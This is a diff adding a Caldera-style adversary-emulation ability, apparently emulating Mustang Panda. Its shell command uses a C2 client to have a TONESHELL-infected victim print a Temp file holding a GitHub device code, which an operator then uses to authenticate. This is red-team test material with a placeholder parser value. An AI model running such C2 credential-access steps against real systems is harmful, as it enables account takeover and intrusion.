@@ -1,0 +1,43 @@
+- tactic: credential-access
+  technique_name: Credentials In Files
+  technique_id: T1552.001
+  name: MP-3d Read GitHub device code
+  description: T1552.001 - doc device code tu file, operator dung de auth GitHub thu
+    cong (manual gate)
+  executors:
+  - name: sh
+    platform: linux
+    command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer;
+      VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo
+      "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID"
+      > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task
+      $VID ''{"id": 5, "taskNum": 8, "args": "cmd /c type C:\\Users\\#{user.name}\\AppData\\Local\\Temp\\temp_from_server.dat"}''
+      | tee /tmp/mp_device_code.txt; sleep 5;
+
+      '
+    code: null
+    language: null
+    build_target: null
+    payloads: []
+    uploads: []
+    timeout: 180
+    parsers:
+    - module: regex.something.go.here
+      parserconfigs:
+      - source: github.device_code
+        edge: ''
+        target: ''
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - credential-access
+  additional_info: {}
+  access: {}
+  singleton: false
+  plugin: ''
+  delete_payload: true
+  id: 00000000-0000-4000-8000-00000000000c
